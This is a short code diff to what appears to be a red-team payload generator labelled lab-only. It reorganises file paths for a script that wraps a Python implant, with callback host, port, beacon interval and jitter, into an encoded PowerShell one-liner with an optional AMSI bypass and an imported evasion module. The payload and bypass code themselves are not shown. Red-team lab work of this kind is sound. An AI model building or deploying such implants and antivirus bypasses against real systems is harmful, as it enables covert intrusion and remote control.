@@ -11,9 +11,14 @@ PowerShell Payload (`.ps1`)。
 import argparse
 import base64
 import gzip
+import sys
 from pathlib import Path
 
-# 从我们的后端导入 Evasion 模块
+# 確保專案根目錄在 path（腳本位於 lab_only/standalone/）
+_ROOT = Path(__file__).resolve().parent.parent.parent
+if str(_ROOT) not in sys.path:
+    sys.path.insert(0, str(_ROOT))
+
 from crto_red_team_assistant import Evasion
 
 def generate_payload(lhost: str, lport: int, interval: int, jitter: float, out_file: str, amsi_bypass: bool):
@@ -21,8 +26,9 @@ def generate_payload(lhost: str, lport: int, interval: int, jitter: float, out_f
     生成一个经过编码的 PowerShell one-liner payload，可选择性地包含 AMSI bypass。
     """
     try:
-        implant_code = Path("advanced_implant.py").read_text(encoding="utf-8")
-        print("[*] 正在讀取植入物原始碼從: advanced_implant.py")
+        implant_path = Path(__file__).parent / "advanced_implant.py"
+        implant_code = implant_path.read_text(encoding="utf-8")
+        print("[*] 正在讀取植入物原始碼從:", implant_path)
 
         # 将参数插入到 Python 脚本的 argparse 默认值中
         # 这是一种不太优雅但有效的方法，避免了将参数传递给 python -c
@@ -83,7 +89,7 @@ python -c $code;
             print("-" * 70)
 
     except FileNotFoundError:
-        print("[-] 错误: 'advanced_implant.py' 未找到。请确保它与此脚本在同一目录下。")
+        print("[-] 错误: 'advanced_implant.py' 未找到。请确保它与 payload_generator.py 在 lab_only/standalone/ 同一目录下。")
     except Exception as e:
         print(f"[-] 生成 payload 时发生错误: {e}")
 
